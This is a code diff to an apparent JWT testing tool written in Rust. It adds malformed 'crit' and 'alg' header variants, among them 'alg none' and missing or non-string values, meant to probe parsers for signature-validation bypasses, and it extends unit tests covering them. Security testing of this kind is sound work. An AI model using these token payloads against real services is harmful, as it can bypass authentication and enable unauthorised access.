@@ -434,6 +434,12 @@ pub fn generate_crit_payload(token: &str) -> Result<Vec<String>> {
         json!({ "alg": "none", "typ": "JWT", "crit": ["alg"] }),
         // Empty crit — some libs misparse and skip signature validation
         json!({ "alg": "HS256", "typ": "JWT", "crit": [] }),
+        // Invalid crit types — RFC 7515 requires an array of strings.
+        json!({ "alg": "HS256", "typ": "JWT", "crit": "b64" }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": serde_json::Value::Null }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": { "name": "b64" } }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": [null] }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": ["b64", "b64"] }),
     ];
 
     let mut payloads = Vec::with_capacity(variants.len());
@@ -692,15 +698,20 @@ pub fn generate_typ_confusion_payload(token: &str) -> Result<Vec<String>> {
 
 /// Generate `alg` edge-value header payloads.
 ///
-/// Probes parser quirks: empty, null, whitespace-padded, mixed-case, array
-/// forms. Each header is emitted unsigned (header.payload) because the
-/// interesting behaviour is the parser's interpretation of `alg`.
+/// Probes parser quirks: missing, empty, null, boolean, numeric, object,
+/// whitespace-padded, mixed-case, and array forms. Each header is emitted
+/// unsigned (header.payload) because the interesting behaviour is the
+/// parser's interpretation of `alg`.
 pub fn generate_alg_edge_payload(token: &str) -> Result<Vec<String>> {
     let claims_part = extract_claims_part(token)?;
 
     let variants: Vec<serde_json::Value> = vec![
+        json!({ "typ": "JWT" }),
         json!({ "alg": "",        "typ": "JWT" }),
         json!({ "alg": serde_json::Value::Null, "typ": "JWT" }),
+        json!({ "alg": false, "typ": "JWT" }),
+        json!({ "alg": 0, "typ": "JWT" }),
+        json!({ "alg": { "name": "HS256" }, "typ": "JWT" }),
         json!({ "alg": " HS256 ", "typ": "JWT" }),
         json!({ "alg": "\tHS256", "typ": "JWT" }),
         json!({ "alg": "hs256",   "typ": "JWT" }),
@@ -2694,16 +2705,49 @@ mod tests {
     #[test]
     fn test_generate_alg_edge_variants() {
         let payloads = generate_alg_edge_payload(DUMMY_TOKEN).expect("alg edge ok");
-        // Empty string, null, and an array variant must each appear.
-        let algs: Vec<serde_json::Value> = payloads
+        let headers: Vec<Value> = payloads
             .iter()
-            .filter_map(|p| get_header_from_token(p).and_then(|h| h.get("alg").cloned()))
+            .filter_map(|p| get_header_from_token(p))
             .collect();
+        let algs: Vec<serde_json::Value> = headers
+            .iter()
+            .filter_map(|header| header.get("alg").cloned())
+            .collect();
+        assert!(headers
+            .iter()
+            .any(|header| !header.as_object().unwrap().contains_key("alg")));
         assert!(algs
             .iter()
             .any(|v| v == &serde_json::Value::String(String::new())));
         assert!(algs.iter().any(|v| v == &serde_json::Value::Null));
         assert!(algs.iter().any(|v| v.is_array()));
+        assert!(algs.iter().any(Value::is_boolean));
+        assert!(algs.iter().any(Value::is_number));
+        assert!(algs.iter().any(Value::is_object));
+    }
+
+    #[test]
+    fn test_crit_payloads_cover_malformed_types() {
+        let headers: Vec<Value> = generate_crit_payload(DUMMY_TOKEN)
+            .expect("crit probes")
+            .iter()
+            .filter_map(|payload| get_header_from_token(payload))
+            .collect();
+        assert!(headers
+            .iter()
+            .any(|header| { header.get("crit").is_some_and(|value| !value.is_array()) }));
+        assert!(headers.iter().any(|header| {
+            header
+                .get("crit")
+                .and_then(Value::as_array)
+                .is_some_and(|values| values.iter().any(Value::is_null))
+        }));
+        assert!(headers.iter().any(|header| {
+            header
+                .get("crit")
+                .and_then(Value::as_array)
+                .is_some_and(|values| values.len() == 2 && values[0] == values[1])
+        }));
     }
 
     #[test]
